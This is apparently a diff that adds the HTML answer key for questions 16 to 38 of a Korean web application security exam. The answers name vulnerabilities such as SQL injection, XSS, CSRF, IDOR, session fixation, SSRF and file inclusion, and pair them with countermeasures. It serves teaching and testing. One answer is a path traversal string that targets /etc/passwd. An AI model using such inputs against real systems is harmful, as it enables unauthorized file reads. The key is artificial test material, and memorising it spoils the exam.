+<tr><td class="c"><a href="#q16">16</a></td><td>단답</td><td>../../etc/passwd</td></tr>
+<tr><td class="c"><a href="#q17">17</a></td><td>단답</td><td>allow_url_include</td></tr>
+<tr><td class="c"><a href="#q18">18</a></td><td>단답</td><td>㉠ <code>jung|20261209093105</code> ㉡ 세션 예측(불충분한 세션 관리) ㉢ CSPRNG</td></tr>
+<tr><td class="c"><a href="#q19">19</a></td><td>단답</td><td>㉠ 세션 고정 ㉡ 로그인 성공 시 세션 무효화 후 새 ID 발급</td></tr>
+<tr><td class="c"><a href="#q20">20</a></td><td>단답</td><td>㉠ 분 ㉡ COOKIE</td></tr>
+<tr><td class="c"><a href="#q21">21</a></td><td>단답</td><td>㉠ 시간 기반 블라인드 SQL 인젝션 ㉡ n ㉢ SQL 삽입</td></tr>
+<tr><td class="c"><a href="#q22">22</a></td><td>단답</td><td>㉠ IDOR(안전하지 않은 직접 객체 참조) ㉡ 조회 조건에 세션 사용자 ID로 소유자 확인</td></tr>
+<tr><td class="c"><a href="#q23">23</a></td><td>단답</td><td>㉠ 정보 누출 ㉡ expose_php</td></tr>
+<tr><td class="c"><a href="#q24">24</a></td><td>단답</td><td>㉠ 프로세스 검증 누락 ㉡ 단계 완료 상태를 서버 세션에 기록하고 다음 단계에서 확인</td></tr>
+<tr><td class="c"><a href="#q25">25</a></td><td>서술</td><td>구조 먼저 확정·값은 나중에 바인딩 → 입력이 문법 불가. 바인딩 불가 자리는 허용 목록</td></tr>
+<tr><td class="c"><a href="#q26">26</a></td><td>서술</td><td>XSS=스크립트 실행, 응답 읽기 가능, 출력 인코딩 / CSRF=요청 위조, 응답 읽기 불가·불필요, 토큰·재인증</td></tr>
+<tr><td class="c"><a href="#q27">27</a></td><td>서술</td><td>실행 파일 업로드 + URL로 실행 → 허용 목록·내용 검사 / 웹 루트 밖·난수 이름·실행 권한 제거</td></tr>
+<tr><td class="c"><a href="#q28">28</a></td><td>서술</td><td>허용 목록, 해석 IP 내부 대역 차단, 스킴 제한, 리다이렉트 금지, 출구 통제 / 우회 표기 때문에 해석된 IP로 판단</td></tr>
+<tr><td class="c"><a href="#q29">29</a></td><td>서술</td><td>실제 경로로 바꾼 뒤 기준 디렉터리 안인지 검사 / 정규화 전 문자열 검사·범위 검사 부재</td></tr>
+<tr><td class="c"><a href="#q30">30</a></td><td>서술</td><td>생성(난수) · 전달(쿠키, Secure·HttpOnly·SameSite) · 갱신(로그인 시 재발급) · 만료(유휴·로그아웃 폐기)</td></tr>
+<tr><td class="c"><a href="#q31">31</a></td><td>서술</td><td>DBMS·구조·버전 노출 / web.xml error-page, display_errors=Off·log_errors=On</td></tr>
+<tr><td class="c"><a href="#q32">32</a></td><td>서술</td><td>㉠ SQLi 보완 ㉡ SQLi 근본 ㉢ IDOR 근본 ㉣ SQLi 보완 ㉤ 둘 다 보완 / 싱크를 모르고 허용 문자가 특수문자가 됨, 남의 번호도 형식은 맞음</td></tr>
+<tr><td class="c"><a href="#q33">33</a></td><td>실무</td><td>SQL 인젝션(2·3), 경로 조작(4), 반사형 XSS(5), 명령 실행(7) / 크기 차이=조건 평가 / 본문은 로그에 없음</td></tr>
+<tr><td class="c"><a href="#q34">34</a></td><td>실무</td><td>3~5행(5행만도 인정) SQL 인젝션, 8~9행 저장형 XSS, 10행 반사형 XSS → Prepared Statement, c:out, 숫자 검증</td></tr>
+<tr><td class="c"><a href="#q35">35</a></td><td>실무</td><td>Content-Type은 클라이언트 값 / 원래 이름 그대로·웹 루트 안 저장 / 허용 목록·웹 루트 밖·난수 이름·실행 권한 제거</td></tr>
+<tr><td class="c"><a href="#q36">36</a></td><td>실무</td><td>세션 고정, 쿠키 속성 누락, URL 세션 ID, 불충분한 세션 만료</td></tr>
+<tr><td class="c"><a href="#q37">37</a></td><td>실무</td><td>(가) 성공 (나) 성공 (다) 실패 / 키 허용 목록 include, allow_url_include=Off, open_basedir</td></tr>
+<tr><td class="c"><a href="#q38">38</a></td><td>실무</td><td>파라미터 변조 / 2행 단가·1행 수량·3행 할인율 / 단가 DB 조회, 수량 범위 검증, 쿠폰 서버 조회</td></tr>
+</tbody>
+</table>
+</div>
+
+</body>
+</html>
